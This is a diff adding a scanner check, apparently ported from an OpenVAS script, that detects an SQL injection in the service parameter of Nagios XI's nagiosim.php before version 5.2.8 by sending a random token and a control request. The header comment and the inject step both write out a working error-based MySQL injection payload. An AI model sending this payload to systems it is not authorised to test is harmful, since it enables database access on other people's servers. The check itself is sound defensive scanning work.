@@ -1,0 +1,108 @@
+# Nagios XI nagiosim.php service parameter SQL injection (no CVE)
+#
+# includes/components/nagiosim/nagiosim.php of Nagios XI before 5.2.8 builds an SQL statement from the service
+# parameter, so a quote breaks out of the string. The error-based payload makes the database print a value of the
+# scanner's choosing in its duplicate-entry error.
+#
+# Detection (QoD 75, read-only), under /nagiosxi and the web root:
+#   1. GET <dir>/includes/components/nagiosim/nagiosim.php?mode=resolve&host=a&service='+AND+(SELECT+1+FROM(SELECT+
+#      COUNT(*),CONCAT('|',(SELECT+0x<hex of a random token>),'|',FLOOR(RAND(0)*2))x+FROM+INFORMATION_SCHEMA.
+#      CHARACTER_SETS+GROUP+BY+x)a)+OR+' (the NVT's request with a random token instead of "SQL-Injection-Test")
+#      answers with the token, or with the PostgreSQL "relation information_schema.character_sets does not exist"
+#      error, which proves the statement was run by the database.
+#   2. Control: the same request with a plain service value must show neither, so pages that always print errors are
+#      not reported.
+#
+# Ported from OpenVAS/Greenbone NASL 2016/gb_nagios_xi_multiple_vulnerabilities_06_16.nasl (GPL-2.0-only)
+# (OID 1.3.6.1.4.1.25623.1.0.105749); improvement: random token and plain-value control.
+uid: e19a4c60-d8b3-4752-a1f7-3c05b92d6e88
+name: "Nagios XI nagiosim.php service parameter SQL injection"
+description: |
+  The nagiosim component of Nagios XI before 5.2.8 passes the service parameter of nagiosim.php to an SQL statement
+  without sanitising it, so a crafted value runs SQL and its result is printed in the database error.
+
+  This check requests nagiosim.php under /nagiosxi and the web root with an error-based payload that makes the
+  database print a random token, and reports the flaw when the token (or the PostgreSQL information_schema error)
+  comes back. The same request with a plain service value must not show either. The requests only read.
+cves: []
+severity: high
+category: sqli
+confidence_base: 0.30
+tags: [nagios-xi, sqli, php]
+services: [http, https]
+author: noctis
+version: "1.0.0"
+references:
+  - "https://www.exploit-db.com/search?q=nagios+xi"
+  # OpenVAS/Greenbone NASL 2016/gb_nagios_xi_multiple_vulnerabilities_06_16.nasl (GPL-2.0-only)
+
+steps:
+  - id: gen
+    action: script
+    code: |
+      let t = "noctis" + rand_hex(6);
+      #{ tok: t, hx: hexstr(t) }
+    store_as: g
+
+  - id: init-ctl
+    action: set_var
+    var_name: ctl
+    var_value: {status: 0, body: ""}
+    loop:
+      var: dir
+      over: ["/nagiosxi", ""]
+
+  - id: init-inj
+    action: set_var
+    var_name: inj
+    var_value: {status: 0, body: ""}
+
+  - id: control
+    action: http_request
+    method: GET
+    port: "{{port}}"
+    path: "{{dir}}/includes/components/nagiosim/nagiosim.php?mode=resolve&host=a&service=a"
+    tls_insecure: true
+    follow_redirects: false
+    timeout_secs: 15
+    store_as: ctl
+
+  - id: gate
+    action: script
+    code: |
+      let b = if type_of(ctl.body) == "string" { ctl.body } else { "" };
+      #{ ok: ctl.status > 0 && ctl.status != 404 && stridx(b, g.tok) < 0 && stridx(b, "information_schema.character_sets") < 0 }
+    store_as: gt
+
+  - id: inject
+    action: http_request
+    method: GET
+    port: "{{port}}"
+    path: "{{dir}}/includes/components/nagiosim/nagiosim.php?mode=resolve&host=a&service='+AND+(SELECT+1+FROM(SELECT+COUNT(*),CONCAT('|',(SELECT+0x{{g.hx}}),'|',FLOOR(RAND(0)*2))x+FROM+INFORMATION_SCHEMA.CHARACTER_SETS+GROUP+BY+x)a)+OR+'"
+    condition: "gt.ok"
+    tls_insecure: true
+    follow_redirects: false
+    timeout_secs: 15
+    store_as: inj
+
+  - id: check
+    action: script
+    code: |
+      let b = if type_of(inj.body) == "string" { inj.body } else { "" };
+      #{ ok: gt.ok && inj.status > 0 && (stridx(b, g.tok) >= 0 || ereg("relation \"information_schema\\.character_sets\" does not exist", b)) }
+    store_as: res
+
+  - id: report
+    action: match
+    source: res.ok
+    pattern: "^true$"
+    condition: "res.ok"
+    on_match:
+      finding:
+        title: "Nagios XI nagiosim.php service parameter SQL injection"
+        description: "nagiosim.php returned the database error of an injected statement (the chosen token or the information_schema error) for a crafted service value, while a plain value did not."
+        remediation: "Upgrade Nagios XI to 5.2.8 or later."
+        confidence_delta: 0.45
+        qod: 75
+        evidence: "GET {{dir}}/includes/components/nagiosim/nagiosim.php with an error-based payload in service returned the database error"
+      stop: true
